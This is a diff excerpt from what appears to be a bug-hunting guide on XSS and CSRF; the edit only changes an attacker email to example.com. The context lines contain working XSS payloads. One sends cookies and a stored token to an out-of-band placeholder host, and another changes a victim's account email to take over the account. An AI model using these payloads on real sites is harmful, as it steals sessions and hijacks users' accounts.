@@ -40,7 +40,7 @@ Most apps have tokens/SameSite — hunt the **gaps**, and only on **sensitive ac
 fetch('https://OOB/?c='+btoa(document.cookie+'|'+localStorage.getItem('token')))
 // or drive an authenticated state-change as the victim (change email → ATO)
 fetch('/api/account',{method:'POST',credentials:'include',headers:{'content-type':'application/json'},
-  body:JSON.stringify({email:'attacker@x.com'})})
+  body:JSON.stringify({email:'attacker@example.com'})})
 ```
 **Highest value:** stored XSS in an **admin** panel → admin takeover; XSS that reads an httpOnly-exempt
 token or CSRF token → full ATO. Detection sources/sinks + CSP bypasses are in [payloads.md](payloads.md).
